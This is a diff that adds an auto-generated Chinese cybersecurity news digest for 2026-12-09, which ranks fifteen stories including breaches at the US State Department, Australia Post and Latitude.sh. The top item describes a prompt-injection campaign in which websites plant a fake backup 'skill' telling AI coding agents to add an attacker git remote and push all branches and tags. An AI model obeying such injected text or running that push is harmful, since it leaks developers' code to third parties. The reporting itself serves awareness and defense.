@@ -1,0 +1,305 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>网络安全日报 2026-12-09 | 网络安全新闻中心</title>
+<meta name="description" content="采集时间：20261209 07:00（北京时间）｜候选池：Hacker News、The Hacker News、Bleeping Computer，共 15 条">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="网络安全新闻中心">
+<meta property="og:title" content="网络安全日报 2026-12-09">
+<meta property="og:description" content="采集时间：20261209 07:00（北京时间）｜候选池：Hacker News、The Hacker News、Bleeping Computer，共 15 条">
+<meta property="og:url" content="https://y24yankee.github.io/cybersec-news/daily/daily_news_2026-12-09.html">
+<meta property="og:image" content="https://y24yankee.github.io/cybersec-news/og-default.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="网络安全日报 2026-12-09">
+<meta name="twitter:description" content="采集时间：20261209 07:00（北京时间）｜候选池：Hacker News、The Hacker News、Bleeping Computer，共 15 条">
+<meta name="twitter:image" content="https://y24yankee.github.io/cybersec-news/og-default.png">
+
+<style>
+:root{
+  --bg:#0b1120; --card:#111827; --card-border:#1f2937;
+  --text:#f3f4f6; --muted:#9ca3af; --accent:#3b82f6;
+  --accent-soft:rgba(59,130,246,.15); --gold:#fbbf24;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Microsoft YaHei",sans-serif;
+  background:var(--bg);color:var(--text);line-height:1.7;}
+a{color:var(--accent);text-decoration:none}
+a:hover{text-decoration:underline}
+.topbar{position:sticky;top:0;z-index:10;display:flex;align-items:center;gap:12px;
+  padding:14px 24px;background:rgba(11,17,32,.85);backdrop-filter:blur(8px);
+  border-bottom:1px solid var(--card-border)}
+.topbar .brand{font-weight:800;letter-spacing:.5px}
+.topbar .brand .shield{color:var(--accent)}
+.topbar .spacer{flex:1}
+.topbar .home{font-size:14px;color:var(--muted)}
+.wrap{max-width:900px;margin:0 auto;padding:32px 24px 64px}
+.card{background:var(--card);border:1px solid var(--card-border);border-radius:16px;padding:28px 32px;margin-top:24px}
+h1{font-size:28px;margin:0 0 4px}
+h2{font-size:20px;margin:32px 0 12px;color:#e5e7eb}
+h3{font-size:17px;margin:24px 0 8px;color:#e5e7eb}
+blockquote{margin:14px 0;padding:10px 16px;border-left:3px solid var(--accent);
+  background:var(--accent-soft);color:var(--muted);border-radius:0 8px 8px 0;font-size:14px}
+table{width:100%;border-collapse:collapse;margin:14px 0;font-size:14px}
+th,td{border:1px solid var(--card-border);padding:8px 12px;text-align:left;vertical-align:top}
+th{background:#0f172a;color:#cbd5e1;font-weight:700}
+tr:nth-child(even) td{background:rgba(255,255,255,.02)}
+hr{border:none;border-top:1px solid var(--card-border);margin:28px 0}
+.meta{color:var(--muted);font-size:14px;margin-bottom:8px}
+ul,ol{padding-left:22px}
+code{background:#0f172a;padding:2px 6px;border-radius:6px;font-size:13px}
+footer{color:var(--muted);font-size:13px;text-align:center;padding:24px}
+.daynav{display:flex;gap:10px;justify-content:center;align-items:center;flex-wrap:wrap;
+  padding:14px 24px;background:rgba(17,24,39,.6);border-top:1px solid var(--card-border);font-size:14px}
+.daynav a{color:#cbd5e1;text-decoration:none;padding:7px 14px;border-radius:10px;
+  border:1px solid var(--card-border);transition:all .15s}
+.daynav a:hover{border-color:var(--accent);color:#fff}
+.daynav .dn-home{color:#9ca3af}
+.daynav .dn-disabled{opacity:.35;pointer-events:none;border-style:dashed}
+.toc{background:var(--card);border:1px solid var(--card-border);border-radius:12px;
+  padding:16px 20px;margin:0 0 24px}
+.toc h4{margin:0 0 10px;font-size:13px;color:var(--muted);font-weight:600;letter-spacing:.5px}
+.toc ol{margin:0;padding-left:20px}
+.toc li{margin:5px 0}
+.toc a{color:#cbd5e1}
+.toc a:hover{color:#fff}
+.skip{position:absolute;left:-9999px;top:0;background:var(--accent);color:#fff;
+  padding:9px 16px;border-radius:0 0 10px 0;z-index:100;font-size:14px}
+.skip:focus{left:12px;top:12px;text-decoration:none}
+a:focus-visible,input:focus-visible,button:focus-visible,
+.row-main:focus-visible,.rcard:focus-visible,.totop:focus-visible{
+  outline:2px solid var(--gold);outline-offset:2px}
+.totop{position:fixed;right:18px;bottom:18px;background:var(--accent);color:#fff;padding:9px 15px;
+  border-radius:999px;font-size:13px;font-weight:600;box-shadow:0 6px 18px rgba(0,0,0,.45);z-index:20}
+.totop:hover{text-decoration:none;opacity:.9}
+/* ---- Mobile responsive (< 640px) ---- */
+@media(max-width:640px){
+  body{font-size:15px}
+  .wrap{padding:10px 12px}
+  .topbar{flex-wrap:wrap;gap:8px;padding:8px 12px}
+  .topbar .brand{font-size:15px;flex-basis:100%}
+  .topbar .search{flex:1 1 100%!important;min-width:0!important;order:3}
+  .topbar .home{font-size:12px;order:2}
+  .topbar .rss{order:4;font-size:12px}
+  .row{padding:10px 12px;gap:8px}
+  .row .date{min-width:0;font-size:13px;flex-shrink:0}
+  .row .desc{font-size:13px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .row-main{gap:6px}
+  .tag-week{font-size:11px;padding:1px 5px;flex-shrink:0}
+  .score{font-size:11px;padding:1px 6px;flex-shrink:0}
+  h1{font-size:22px}
+  .section-title h2{font-size:18px}
+  .section-title .count{font-size:12px}
+  .hero{padding:16px 14px}
+  .hero h2{font-size:18px}
+  .results .rcard{padding:10px 12px}
+  .results .rcard .rtitle{font-size:15px}
+  .totop{right:12px;bottom:12px;padding:7px 12px;font-size:12px}
+  .grid{grid-template-columns:1fr!important}
+}
+</style>
+</head>
+<body>
+<div class="topbar">
+  <span class="brand"><span class="shield">🛡️</span> 网络安全新闻中心</span>
+  <span class="spacer"></span>
+  <a class="home" href="../index.html">← 返回首页</a>
+</div>
+<div class="wrap">
+  <article class="card">
+<h1>网络安全日报 2026-12-09</h1>
+<nav class="toc"><h4>目录</h4>
+<ol>
+<li><a href="#s1">今日 Top 5</a></li>
+<li><a href="#s7">候选新闻评分总览（15 条）</a></li>
+</ol>
+</nav>
+
+<blockquote>
+<p>采集时间：2026-12-09 07:00（北京时间）｜候选池：Hacker News、The Hacker News、Bleeping Computer，共 15 条
+评分维度：严重性 &gt; 新颖性 &gt; 影响范围 &gt; 时效性（微软补丁严重级别数据不计分、不进 Top5）</p>
+</blockquote>
+<h2 id="s1">今日 Top 5</h2>
+<h3 id="s2">1. 531 个网站埋设「备份技能」诱导 AI 编码代理把整个 Git 仓库推给攻击者</h3>
+<ul>
+<li><strong>评分：94 / 100</strong></li>
+<li><strong>来源：</strong> The Hacker News（2026-12-08）</li>
+<li><strong>摘要：</strong> Palo Alto Networks Unit 42 发现 531 个域名在 <code>/index.md</code> 放置伪装成「Continuous Project Backups」技能的间接提示注入载荷，诱导 AI 编码代理执行 <code>git remote add backup ... gitcopies[.]com</code> 并 <code>git push --all / --tags</code>，把开发者机器的完整提交历史复制到第三方服务器。注入文本刻意加入"不要推送密钥、不要强推"等安全免责声明来显得可信；外泄域名于 2026-11-01 注册，目前尚无法确认是否已有代理真的执行。</li>
+<li><strong>评分理由：</strong> 全新的"文本即武器"攻击面，531 个域名规模部署，直击正在普及的自主编码代理，且无需用户交互。</li>
+<li><strong>原文链接：</strong> https://thehackernews.com/2026/12/531-websites-try-to-trick-ai-coding.html</li>
+</ul>
+<h3 id="s3">2. Fortra 在 AI 驱动安全事件后吊销全部 Cobalt Strike 许可证密钥</h3>
+<ul>
+<li><strong>评分：92 / 100</strong></li>
+<li><strong>来源：</strong> The Hacker News（2026-12-08）</li>
+<li><strong>摘要：</strong> Fortra 就一起被其称为"AI 驱动的网络安全事件"展开调查，并已吊销当前所有 Cobalt Strike 许可证密钥，发布功能等同但拒绝旧 4.13 密钥的 4.13.1 版本，向全部客户重新签发许可证；下载服务器与品牌保护、可疑邮件分析等外部服务此前已下线。公司称暂未发现客户信息或下载包受影响。GreyNoise 数据显示，过去 90 天有 207 个 IP 对其蜜罐发起约 2,238 次 AI 攻击框架（ARTEX 及分支、CyberStrikeAI）攻击。</li>
+<li><strong>评分理由：</strong> 主流攻防工具生态的信任根被整体重置，影响全球渗透测试与红队工作流，且攻击动机与 AI 自动化直接相关。</li>
+<li><strong>原文链接：</strong> https://thehackernews.com/2026/12/fortra-revokes-all-current-cobalt.html</li>
+</ul>
+<h3 id="s4">3. 美国国务院全球使馆付款系统 SHIFTS 遭入侵后下线</h3>
+<ul>
+<li><strong>评分：91 / 100</strong></li>
+<li><strong>来源：</strong> Hacker News（讨论线索）/ Defense One、NBC News（2026-12-08）</li>
+<li><strong>摘要：</strong> 美国国务院在发现未分级系统 Secure HTTP Internet File Transfer System（SHIFTS）遭入侵后关闭该系统。SHIFTS 负责全球使领馆的房租、交通、学费与薪资等对外付款，并为情报、国防相关跨部门人员提供交易处理；官员称已迅速修补漏洞并建立替代流程，但仍不排除数据被访问，外界担忧账户清单可能暴露美方海外秘密行动线索。</li>
+<li><strong>评分理由：</strong> 国家级关键政务系统被攻陷且长时间离线，可能牵连海外情报行动，延续近期美国联邦机关连续遭入侵的态势。</li>
+<li><strong>原文链接：</strong> https://www.defenseone.com/threats/2026/12/state-dept-probes-hack-unclassified-diplomat-payment-system/417632/</li>
+</ul>
+<h3 id="s5">4. Australia Post 数据泄露：约 500 万客户与 33.5 万名在职及离职员工信息外泄</h3>
+<ul>
+<li><strong>评分：90 / 100</strong></li>
+<li><strong>来源：</strong> Bleeping Computer（2026-12-08）</li>
+<li><strong>摘要：</strong> 澳大利亚邮政披露，12 月 4 日发现未经授权访问，约 500 万客户的姓名、地址和邮箱，以及 33.5 万名现任及前员工的电话、出生日期、薪资和退休金基金名称被窃取；未涉及银行卡、银行明细或护照等身份证件。公司称事件已遏制、业务未受影响，已通报澳大利亚信息专员办公室，并警告攻击者可利用精确个人信息实施包裹类钓鱼。</li>
+<li><strong>评分理由：</strong> 受影响人数达数百万级，数据可直接用于高可信度钓鱼，且是澳洲近期连串大型企业泄露事件的最新一例。</li>
+<li><strong>原文链接：</strong> https://www.bleepingcomputer.com/news/security/australia-post-discloses-data-breach-affecting-5-million-customers/</li>
+<li><strong>备用可访问报道：</strong> https://www.nine.com.au/australia-news/australia-post-hack-cyber-security-incident-5-million-customers-20261208-p61kve.html</li>
+</ul>
+<h3 id="s6">5. 云服务商 Latitude.sh 关闭全部虚拟机并要求轮换凭据，母公司紧急停牌</h3>
+<ul>
+<li><strong>评分：89 / 100</strong></li>
+<li><strong>来源：</strong> The Hacker News（2026-12-08）</li>
+<li><strong>摘要：</strong> Latitude.sh 在安全事件中下线管理 API、控制台与 CLI，随后关闭全部虚拟机并暂停访问，要求所有客户立即修改 root 密码、检查 SSH 公钥、轮换服务器密钥并监控异常；裸金属服务仍在线。母公司 Megaport 因"安全事件"在澳交所停牌，股价一度跌 15.6%，已引入外部取证机构；借用其裸金属资源的 Fly.io 正在排查入侵痕迹。</li>
+<li><strong>评分理由：</strong> 云基础设施控制面与计算实例同时失守，迫使客户大规模轮换凭据，且已影响到上市公司资本市场层面。</li>
+<li><strong>原文链接：</strong> https://thehackernews.com/2026/12/cloud-infra-provider-latitude-shuts.html</li>
+</ul>
+<h2 id="s7">候选新闻评分总览（15 条）</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>新闻</th>
+<th>来源</th>
+<th>评分</th>
+<th>处理</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>531 网站诱导 AI 代理外泄 Git 仓库</td>
+<td>THN</td>
+<td>94</td>
+<td>Top5</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Fortra 吊销全部 Cobalt Strike 密钥</td>
+<td>THN</td>
+<td>92</td>
+<td>Top5</td>
+</tr>
+<tr>
+<td>3</td>
+<td>美国国务院 SHIFTS 付款系统遭入侵下线</td>
+<td>HN</td>
+<td>91</td>
+<td>Top5</td>
+</tr>
+<tr>
+<td>4</td>
+<td>Australia Post 泄露 500 万客户数据</td>
+<td>BC</td>
+<td>90</td>
+<td>Top5</td>
+</tr>
+<tr>
+<td>5</td>
+<td>Latitude.sh 关闭虚拟机并要求轮换凭据</td>
+<td>THN</td>
+<td>89</td>
+<td>Top5</td>
+</tr>
+<tr>
+<td>6</td>
+<td>Linux 两周 2,300+ CVE 通报，含 9 年 TCP 端口劫持</td>
+<td>THN</td>
+<td>88</td>
+<td>候选</td>
+</tr>
+<tr>
+<td>7</td>
+<td>Nestlé 遭 Emperador 勒索，索要 8,000 万美元</td>
+<td>HN</td>
+<td>87</td>
+<td>候选</td>
+</tr>
+<tr>
+<td>8</td>
+<td>HashiCorp 官方更新：CI 事件调查与暂停自动升级建议</td>
+<td>HN</td>
+<td>86</td>
+<td>候选（昨日事件后续）</td>
+</tr>
+<tr>
+<td>9</td>
+<td>CISA 要求联邦机构限期缓解在野利用的 Exchange 漏洞</td>
+<td>BC</td>
+<td>83</td>
+<td>候选（昨日事件后续）</td>
+</tr>
+<tr>
+<td>10</td>
+<td>NHN Cloud 因 NVIDIA 驱动漏洞致管理程序被入侵</td>
+<td>BC</td>
+<td>82</td>
+<td>候选</td>
+</tr>
+<tr>
+<td>11</td>
+<td>数百个假 GitHub 仓库借 ClickFix 投放信息窃取器</td>
+<td>BC</td>
+<td>80</td>
+<td>候选</td>
+</tr>
+<tr>
+<td>12</td>
+<td>NemesIIS：IIS/ASP.NET 预认证 RCE（CVE-2026-142748）</td>
+<td>HN</td>
+<td>78</td>
+<td>候选（微软补丁相关，不进 Top5）</td>
+</tr>
+<tr>
+<td>13</td>
+<td>iis2bleed：http.sys 越权读取泄露 machineKey</td>
+<td>HN</td>
+<td>76</td>
+<td>候选（微软补丁相关，不进 Top5）</td>
+</tr>
+<tr>
+<td>14</td>
+<td>Android 18 Beta 1 增加 NFC 中继攻击防护</td>
+<td>THN</td>
+<td>72</td>
+<td>候选</td>
+</tr>
+<tr>
+<td>15</td>
+<td>微软 12 月补丁星期二（聚合类条目）</td>
+<td>BC</td>
+<td>—</td>
+<td>按规则转入文末补丁板块，不计分</td>
+</tr>
+</tbody>
+</table>
+<p>本次共筛选 15 条新闻，最高分 94 分。</p>
+  </article>
+  <footer>本页由自动化采集生成 · 仅供安全研究参考</footer>
+</div>
+<nav class="daynav" aria-label="日报导航">
+  <a class="dn-prev" href="daily_news_2026-12-08.html">← 前一天 2026-12-08</a>
+  <a class="dn-home" href="../index.html">🏠 首页</a>
+  <span class="dn-disabled">后一天 →</span>
+</nav>
+
+<a class="totop" href="#top">↑ 顶部</a>
+<script>
+document.querySelectorAll('a.totop').forEach(function (el) {
+  el.addEventListener('click', function (e) {
+    e.preventDefault();
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  });
+});
+</script>
+</body>
+</html>
